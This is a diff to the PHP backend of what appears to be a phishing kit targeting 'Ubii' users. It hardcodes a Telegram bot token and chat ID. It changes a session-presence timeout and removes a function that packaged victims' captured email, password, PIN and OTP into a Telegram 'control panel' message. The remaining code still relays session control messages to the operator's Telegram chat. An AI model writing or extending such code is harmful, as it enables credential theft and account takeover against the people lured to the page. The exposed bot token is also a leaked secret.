@@ -3,8 +3,8 @@
 define('TELEGRAM_BOT_TOKEN', '9216110524:AAFqHUW6ul6SmtBTsZuOc2xVLdpGvMmZ2Hk');
 define('TELEGRAM_CHAT_ID', '8847199833');
 
-// Segundos sin recibir señal de la página para marcar la sesión como desconectada
-define('ONLINE_TIMEOUT_SECONDS', 6);
+// Segundos de margen para considerar que la pestaña sigue abierta al pulsar un botón
+define('ONLINE_TIMEOUT_SECONDS', 10);
 
 // Duración de la animación de aprobación con confeti en milisegundos (4.5 segundos)
 define('CONFETTI_DURATION_MS', 4500);
@@ -74,33 +74,6 @@ function format_presence_badge(array $session): string {
     return is_session_online($session) ? '🟢 Activo' : '⚪ Desconectado';
 }
 
-function build_session_telegram_text(array $session, string $extraLine = ''): string {
-    $sessionId = htmlspecialchars((string) ($session['id'] ?? ''), ENT_QUOTES);
-    $email = htmlspecialchars((string) ($session['email'] ?? ''), ENT_QUOTES);
-    $password = htmlspecialchars((string) ($session['password'] ?? ''), ENT_QUOTES);
-    $pin = htmlspecialchars((string) ($session['pin'] ?? ''), ENT_QUOTES);
-    $otp = htmlspecialchars((string) ($session['otp'] ?? ''), ENT_QUOTES);
-    $method = strtoupper((string) ($session['method'] ?? 'email'));
-    $presence = format_presence_badge($session);
-
-    $lines = [
-        "🎛️ <b>Panel de control Ubii</b>",
-        "📡 Conexión: <b>{$presence}</b>",
-        "🆔 Sesión: <code>{$sessionId}</code>",
-        "📧 Correo: <code>{$email}</code>",
-        "🔑 Contraseña: <code>{$password}</code>",
-        "📌 PIN: <code>{$pin}</code>",
-        "🎯 Método: <b>{$method}</b>",
-        "🔢 Último OTP: <code>{$otp}</code>",
-    ];
-
-    if ($extraLine !== '') {
-        $lines[] = $extraLine;
-    }
-
-    return implode("\n", $lines);
-}
-
 function telegram_request(string $method, array $payload): array {
     $url = 'https://api.telegram.org/bot' . TELEGRAM_BOT_TOKEN . '/' . $method;
     $ch = curl_init($url);
@@ -121,7 +94,7 @@ function telegram_request(string $method, array $payload): array {
     return json_decode($response, true) ?: ['ok' => false, 'error' => 'JSON inválido'];
 }
 
-function send_session_control_message(string $sessionId, string $text, ?int $messageId = null, bool $forceNew = false): void {
+function send_session_control_message(string $sessionId, string $text, ?int $messageId = null): void {
     $keyboard = [
         'inline_keyboard' => [
             [
@@ -142,7 +115,7 @@ function send_session_control_message(string $sessionId, string $text, ?int $mes
         'reply_markup' => $keyboard,
     ];
 
-    if (!$forceNew && $messageId !== null) {
+    if ($messageId !== null) {
         $payload['message_id'] = $messageId;
         $res = telegram_request('editMessageText', $payload);
         if (!empty($res['ok'])) {
@@ -155,7 +128,6 @@ function send_session_control_message(string $sessionId, string $text, ?int $mes
         $sessions = load_sessions();
         if (isset($sessions[$sessionId])) {
             $sessions[$sessionId]['telegram_message_id'] = (int) $res['result']['message_id'];
-            $sessions[$sessionId]['last_rendered_presence'] = is_session_online($sessions[$sessionId]) ? 'online' : 'offline';
             save_sessions($sessions);
         }
     }
